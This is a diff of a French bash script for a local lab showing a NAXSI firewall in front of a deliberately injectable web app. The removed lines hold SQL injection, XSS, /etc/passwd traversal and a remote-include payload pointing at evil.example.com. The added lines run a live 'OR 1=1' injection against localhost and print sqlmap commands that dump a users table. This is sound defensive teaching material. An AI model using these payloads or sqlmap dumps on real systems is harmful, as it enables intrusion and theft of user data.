@@ -1,35 +1,30 @@
 #!/usr/bin/env bash
-# Envoie une série de requêtes légitimes et malveillantes au WAF.
-# Attendu : 200 pour les légitimes, 403 pour les attaques.
+# Démontre le lab : injection fonctionnelle en direct, bloquée via le WAF.
 set -u
-BASE="${1:-http://localhost:8080}"
+DIRECT="${1:-http://localhost:5000}"   # webapp sans WAF
+WAF="${2:-http://localhost:8080}"      # webapp derrière NAXSI
 
-probe() {
-  local label="$1" url="$2"; shift 2
-  local code
-  code=$(curl -s -o /dev/null -w '%{http_code}' "$@" "$url")
-  case "$code" in
-    403) printf '  \033[32m%-3s BLOQUÉ \033[0m %s\n' "$code" "$label" ;;
-    200) printf '  \033[33m%-3s PASSÉ  \033[0m %s\n' "$code" "$label" ;;
-    *)   printf '  \033[31m%-3s ???    \033[0m %s\n' "$code" "$label" ;;
-  esac
-}
+code() { curl -s -o /dev/null -w '%{http_code}' "$@"; }
+n_products() { curl -s "$1" | grep -o '<li>#' | wc -l; }
 
-echo "== Trafic légitime (doit passer en 200) =="
-probe "page d'accueil"            "$BASE/"
-probe "query string normale"     "$BASE/search?q=nginx+waf"
-probe "POST normal"              "$BASE/login" -d 'user=theo&pass=hunter2'
+echo "== Site direct (port 5000, SANS WAF) =="
+printf '  accueil                  -> %s\n' "$(code "$DIRECT/")"
+printf '  /product?id=1 (1 produit)-> %s produit(s)\n' "$(n_products "$DIRECT/product?id=1")"
+printf '  /product?id=0 OR 1=1     -> %s produit(s)  (injection: toute la table)\n' \
+       "$(n_products "$DIRECT/product?id=0%20OR%201=1")"
 
 echo
-echo "== Attaques (doivent être bloquées en 403) =="
-probe "SQLi union select"        "$BASE/?id=1+UNION+SELECT+1,2,3--"
-probe "SQLi tautologie"          "$BASE/?id=1%27+OR+%271%27%3D%271"
-probe "XSS script tag"           "$BASE/?q=%3Cscript%3Ealert(1)%3C/script%3E"
-probe "XSS onerror"              "$BASE/?q=%3Cimg+src%3Dx+onerror%3Dalert(1)%3E"
-probe "path traversal"           "$BASE/?file=../../../../etc/passwd"
-probe "RFI"                      "$BASE/?page=http://evil.example.com/shell.txt"
-probe "SQLi dans le body"        "$BASE/login" -d "user=admin'--&pass=x"
-probe "XSS dans un header"       "$BASE/" -H "User-Agent: <script>alert(1)</script>"
+echo "== Même site via NAXSI (port 8080) =="
+printf '  accueil                  -> %s\n' "$(code "$WAF/")"
+printf '  /product?id=1 (légitime) -> %s\n' "$(code "$WAF/product?id=1")"
+printf '  /product?id=1 UNION ...   -> %s (bloqué)\n' \
+       "$(code "$WAF/product?id=1+UNION+SELECT+1,2,3--")"
 
 echo
-echo "Alertes NAXSI :  docker compose logs waf | grep NAXSI_FMT"
+echo "== sqlmap =="
+echo "  Direct (réussit)  : uv run sqlmap -u '$DIRECT/product?id=1' --batch --dbms=mysql"
+echo "  Dump users        : uv run sqlmap -u '$DIRECT/product?id=1' --batch -D shop -T users --dump"
+echo "  Via WAF (bloqué)  : uv run sqlmap -u '$WAF/product?id=1' --batch"
+echo "  Login POST        : uv run sqlmap -u '$DIRECT/login' --data='user=alice&pass=x' --batch"
+echo
+echo "  Blocages NAXSI    : docker compose logs waf | grep NAXSI_FMT"
